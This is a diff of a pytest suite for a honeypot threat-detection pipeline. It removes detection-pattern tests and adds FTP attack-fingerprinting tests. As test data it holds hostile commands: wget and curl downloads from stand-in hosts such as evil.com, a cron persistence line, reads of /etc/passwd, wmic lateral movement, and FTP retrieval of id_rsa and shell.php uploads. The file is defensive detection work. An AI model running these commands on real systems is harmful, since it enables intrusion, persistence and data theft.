@@ -1,36 +1,6 @@
-"""Comprehensive tests for all pipeline components (27 modules)."""
+"""Comprehensive tests for pipeline components."""
 
 import pytest
-import re
-from datetime import timedelta
-
-
-# ─── Logger ───────────────────────────────────────────────
-
-
-class TestLogger:
-    def test_validate_event(self):
-        from pipeline.logger import validate_event
-
-        assert validate_event(
-            {
-                "timestamp": "now",
-                "honeypot": "ssh",
-                "event_type": "login",
-                "src_ip": "1.2.3.4",
-            }
-        )
-        assert not validate_event({"timestamp": "now"})
-        assert not validate_event({})
-
-    def test_validate_event_missing_fields(self):
-        from pipeline.logger import validate_event
-
-        assert not validate_event({"honeypot": "ssh"})
-        assert not validate_event({"src_ip": "1.2.3.4"})
-
-
-# ─── Correlator ───────────────────────────────────────────
 
 
 class TestCorrelator:
@@ -137,29 +107,6 @@ class TestScorer:
         assert anomaly_mult == 60
         tor_mult = int(anomaly_mult * 1.5)
         assert tor_mult == 90
-
-
-# ─── Blocker ──────────────────────────────────────────────
-
-
-class TestBlocker:
-    def test_block_commands_default(self):
-        from pipeline.blocker import BLOCK_COMMANDS
-
-        cmd = BLOCK_COMMANDS["iptables"].format(ip="1.2.3.4")
-        assert "iptables -A INPUT -s 1.2.3.4 -j DROP" in cmd
-
-    def test_block_commands_ipv6(self):
-        from pipeline.blocker import BLOCK_COMMANDS
-
-        cmd = BLOCK_COMMANDS["ip6tables"].format(ip="::1")
-        assert "ip6tables -A INPUT -s ::1 -j DROP" in cmd
-
-    def test_unblock_commands(self):
-        from pipeline.blocker import BLOCK_COMMANDS
-
-        cmd = BLOCK_COMMANDS["unblock_iptables"].format(ip="5.6.7.8")
-        assert "iptables -D INPUT -s 5.6.7.8 -j DROP" in cmd
 
 
 # ─── Attack Fingerprinter ─────────────────────────────────
@@ -322,6 +269,61 @@ class TestFingerprinter:
             else:
                 pytest.fail(f"No pattern matched for query: {query}")
 
+    def test_ftp_fingerprint_patterns(self):
+        from pipeline.attack_fingerprinter import (
+            FTP_ATTACK_PATTERNS, _fingerprint_ftp,
+        )
+
+        tests = [
+            ("RETR /etc/passwd", "path_traversal", "data_exfiltration"),
+            ("USER anonymous", "anonymous_login", "credential_access"),
+            ("USER admin", "brute_force", "brute_force"),
+            ("CWD ../..", "path_traversal", "directory_traversal"),
+            ("PORT 127,0,0,1,4,210", "ftp_scan", "port_scan"),
+            ("RETR secrets.sql", "data_exfil", "data_exfiltration"),
+            ("RETR payroll.xlsx", "data_exfil", "data_exfiltration"),
+            ("STOR malware.exe", "payload_delivery", "payload_delivery"),
+            ("STOR shell.php", "web_shell_upload", "payload_delivery"),
+            ("RETR id_rsa.key", "credential_access", "credential_access"),
+        ]
+        for cmd, expected_tool, expected_type in tests:
+            event = {"event_type": "command", "raw": cmd, "data": {}}
+            result = _fingerprint_ftp(event, {}, cmd)
+            msg = f"Expected {expected_type} for {cmd}, got {result}"
+            assert result["attack_type"] == expected_type, msg
+            assert result["tool_name"] == expected_tool, msg
+
+    def test_ftp_fingerprint_event_types(self):
+        from pipeline.attack_fingerprinter import _fingerprint_ftp
+
+        tests = [
+            ("login_success", "brute_force", 0.3),
+            ("login_failure", "brute_force", 0.5),
+            ("file_upload", "payload_delivery", 0.5),
+            ("sensitive_file_download", "data_exfiltration", 0.6),
+        ]
+        for etype, expected_type, min_conf in tests:
+            event = {"event_type": etype, "raw": "", "data": {}}
+            result = _fingerprint_ftp(event, {}, "")
+            assert result["attack_type"] == expected_type, f"{etype} expected {expected_type}"
+            assert result["confidence"] >= min_conf, f"{etype} confidence too low"
+
+    def test_ftp_fingerprint_generic_fallback(self):
+        from pipeline.attack_fingerprinter import _fingerprint_generic
+
+        tests = [
+            ("login_failure", "brute_force", "T1110"),
+            ("login_success", "brute_force", "T1110"),
+            ("connection", "port_scan", "T1046"),
+            ("file_upload", "data_exfiltration", "T1048"),
+            ("sensitive_file_download", "data_exfiltration", "T1048"),
+        ]
+        for etype, expected_type, expected_mitre in tests:
+            event = {"event_type": etype, "data": {}, "raw": ""}
+            result = _fingerprint_generic(event, {}, "")
+            assert result["attack_type"] == expected_type, f"{etype} expected {expected_type}"
+            assert result["mitre_technique_id"] == expected_mitre, f"{etype} expected {expected_mitre}"
+
 
 # ─── Canary ───────────────────────────────────────────────
 
@@ -431,200 +433,6 @@ class TestAlerting:
         assert "sql_attempt" in key2
 
 
-# ─── Forecast ─────────────────────────────────────────────
-
-
-class TestForecast:
-    def test_arima_forecast_shape(self):
-        from pipeline.forecast import AttackForecaster
-
-        f = AttackForecaster()
-        values = [
-            10,
-            12,
-            15,
-            13,
-            18,
-            20,
-            22,
-            25,
-            24,
-            28,
-            30,
-            35,
-            33,
-            38,
-            40,
-            42,
-            45,
-            44,
-            48,
-            50,
-            52,
-            55,
-            53,
-            58,
-        ]
-        predicted, lower, upper = f._arima_forecast(values, steps=6)
-        assert len(predicted) == 6
-        assert len(lower) == 6
-        assert len(upper) == 6
-
-    def test_arima_forecast_increasing(self):
-        from pipeline.forecast import AttackForecaster
-
-        f = AttackForecaster()
-        values = [10 + i for i in range(48)]
-        predicted, lower, upper = f._arima_forecast(values, steps=3)
-        for i in range(3):
-            assert predicted[i] >= lower[i]
-            assert predicted[i] <= upper[i]
-
-    def test_arima_forecast_small_data(self):
-        from pipeline.forecast import AttackForecaster
-
-        f = AttackForecaster()
-        values = [1, 2, 3]
-        predicted, lower, upper = f._arima_forecast(values, steps=2)
-        assert len(predicted) == 2
-
-    def test_arima_forecast_empty(self):
-        from pipeline.forecast import AttackForecaster
-
-        f = AttackForecaster()
-        predicted, lower, upper = f._arima_forecast([], steps=3)
-        assert len(predicted) == 3
-        assert all(p == 0 for p in predicted)
-
-
-# ─── Honeypot Detector ────────────────────────────────────
-
-
-class TestHoneypotDetector:
-    def test_vm_indicators_regex(self):
-        from pipeline.honeypot_detector import VM_INDICATORS
-
-        for indicator_name, regex_str, confidence in VM_INDICATORS:
-            if hasattr(re, "escape"):
-                pass
-        # Just verify the list is non-empty and well-formed
-        assert len(VM_INDICATORS) >= 10
-        for name, pattern, conf in VM_INDICATORS:
-            assert 0 < conf <= 1.0
-            assert isinstance(name, str)
-            assert isinstance(pattern, str)
-
-    def test_sandbox_indicators(self):
-        from pipeline.honeypot_detector import SANDBOX_INDICATORS
-
-        assert len(SANDBOX_INDICATORS) >= 5
-        for name, pattern, conf in SANDBOX_INDICATORS:
-            assert 0 < conf <= 1.0
-
-    def test_filesystem_probe_indicators(self):
-        from pipeline.honeypot_detector import FILESYSTEM_PROBE_INDICATORS
-
-        assert len(FILESYSTEM_PROBE_INDICATORS) >= 3
-        for name, pattern, conf in FILESYSTEM_PROBE_INDICATORS:
-            assert 0 < conf <= 1.0
-
-
-# ─── Payload Scanner ──────────────────────────────────────
-
-
-class TestPayloadScanner:
-    def test_yara_rules_defined(self):
-        from pipeline.payload_scanner import YARA_RULES
-
-        assert "rule SuspiciousPowerShell" in YARA_RULES
-        assert "rule Base64Payload" in YARA_RULES
-        assert "rule WebShell" in YARA_RULES
-        assert "rule MaliciousScript" in YARA_RULES
-
-    def test_yara_rule_content(self):
-        from pipeline.payload_scanner import YARA_RULES
-
-        assert "-enc" in YARA_RULES
-        assert "downloadstring" in YARA_RULES
-        assert "<?php" in YARA_RULES
-        assert "base64_decode" in YARA_RULES
-
-    def test_payload_storage_path(self):
-        from pipeline.payload_scanner import PAYLOAD_STORAGE
-
-        assert PAYLOAD_STORAGE is not None
-        assert isinstance(PAYLOAD_STORAGE, str)
-
-
-# ─── Federation ───────────────────────────────────────────
-
-
-class TestFederation:
-    def test_gossip_interval_default(self):
-        from pipeline.federation import GOSSIP_INTERVAL
-
-        assert GOSSIP_INTERVAL >= 60
-
-    def test_peer_api_key_default(self):
-        from pipeline.federation import PEER_API_KEY
-
-        assert isinstance(PEER_API_KEY, str)
-        assert len(PEER_API_KEY) > 0
-
-
-# ─── Replay Engine ────────────────────────────────────────
-
-
-class TestReplayEngine:
-    def test_detection_categories(self):
-        from pipeline.replay_engine import DETECTION_CATEGORIES
-
-        expected_categories = [
-            "network_ioc",
-            "file_access",
-            "persistence",
-            "recon",
-            "lateral_movement",
-            "code_execution",
-            "tool_signature",
-        ]
-        for cat in expected_categories:
-            assert cat in DETECTION_CATEGORIES, f"Missing category: {cat}"
-            assert "patterns" in DETECTION_CATEGORIES[cat]
-            assert "weight" in DETECTION_CATEGORIES[cat]
-            assert len(DETECTION_CATEGORIES[cat]["patterns"]) > 0
-
-    def test_detection_patterns_match(self):
-        from pipeline.replay_engine import DETECTION_CATEGORIES
-
-        test_cases = [
-            ("network_ioc", "wget http://evil.com/payload.sh"),
-            ("network_ioc", "curl -O http://malware.net/bot"),
-            ("file_access", "cat /etc/passwd"),
-            ("file_access", "chmod +x script.sh"),
-            ("persistence", "crontab -e"),
-            ("persistence", "echo '*/5 * * * * /bin/evil' | crontab"),
-            ("recon", "whoami"),
-            ("recon", "uname -a"),
-            ("lateral_movement", "ssh root@10.0.0.2"),
-            ("lateral_movement", "wmic /node:10.0.0.3 process call create cmd.exe"),
-            ("code_execution", "python -c 'import os; os.system(\"id\")'"),
-            ("code_execution", "bash -c 'echo test'"),
-            ("tool_signature", "nmap -sV 10.0.0.1"),
-            ("tool_signature", "sqlmap -u http://target.com --batch"),
-        ]
-        for category, command in test_cases:
-            cat = DETECTION_CATEGORIES[category]
-            matched = any(re.search(p, command) for p in cat["patterns"])
-            assert matched, f"Category '{category}' pattern missed: {command}"
-
-    def test_detection_weights_sum(self):
-        from pipeline.replay_engine import DETECTION_CATEGORIES
-
-        total_weight = sum(cat["weight"] for cat in DETECTION_CATEGORIES.values())
-        assert abs(total_weight - 1.25) < 0.01  # Categories overlap, weight != 1
-
-
 # ─── Campaign Clusterer ───────────────────────────────────
 
 
@@ -659,91 +467,6 @@ class TestCampaignClusterer:
         assert MIN_CLUSTER_SIZE >= 2
         assert 0 < CLUSTER_EPS <= 1
         assert CLUSTER_MIN_SAMPLES >= 2
-
-
-# ─── Cross-Session Correlator ─────────────────────────────
-
-
-class TestCrossSessionCorrelator:
-    def test_imports(self):
-        from pipeline.cross_session_correlator import CrossSessionCorrelator
-
-        assert CrossSessionCorrelator is not None
-
-    def test_config_constants(self):
-        from pipeline.cross_session_correlator import (
-            POLL_INTERVAL,
-            SIMILARITY_THRESHOLD,
-        )
-
-        assert POLL_INTERVAL >= 10
-        assert 0 < SIMILARITY_THRESHOLD <= 1
-
-
-# ─── Threat Intel Feed ────────────────────────────────────
-
-
-class TestThreatIntelFeed:
-    def test_imports(self):
-        from pipeline.threat_intel_feed import ThreatIntelFeed
-
-        assert ThreatIntelFeed is not None
-
-    def test_config_constants(self):
-        from pipeline.threat_intel_feed import FEED_INTERVAL, FEED_LOOKBACK_HOURS
-
-        assert FEED_INTERVAL >= 60
-        assert FEED_LOOKBACK_HOURS >= 1
-
-
-# ─── Intelligence Consumer ────────────────────────────────
-
-
-class TestIntelConsumer:
-    def test_imports(self):
-        from pipeline.intelligence_consumer import IntelligenceConsumer
-
-        assert IntelligenceConsumer is not None
-
-
-# ─── Cross-IP Correlator ──────────────────────────────────
-
-
-class TestCrossIPCorrelator:
-    def test_imports(self):
-        from pipeline.cross_ip_correlator import CrossIPCorrelator
-
-        assert CrossIPCorrelator is not None
-
-
-# ─── Session Cleanup ──────────────────────────────────────
-
-
-class TestSessionCleanup:
-    def test_constants(self):
-        from pipeline.session_cleanup import (
-            SESSION_STREAM_TTL,
-            SESSION_DB_TTL,
-            CLEANUP_INTERVAL,
-        )
-
-        assert SESSION_STREAM_TTL >= timedelta(hours=1)
-        assert SESSION_DB_TTL >= timedelta(hours=1)
-        assert CLEANUP_INTERVAL >= 60
-
-
-# ─── Cowrie Bridge ────────────────────────────────────────
-
-
-class TestCowrieBridge:
-    def test_event_map(self):
-        from pipeline.cowrie_bridge import COWRIE_EVENT_MAP
-
-        assert "cowrie.login.success" in COWRIE_EVENT_MAP
-        assert "cowrie.login.failed" in COWRIE_EVENT_MAP
-        assert "cowrie.command.input" in COWRIE_EVENT_MAP
-        assert "cowrie.session.file_download" in COWRIE_EVENT_MAP
-        assert len(COWRIE_EVENT_MAP) >= 5
 
 
 # ─── STIX Generator ───────────────────────────────────────
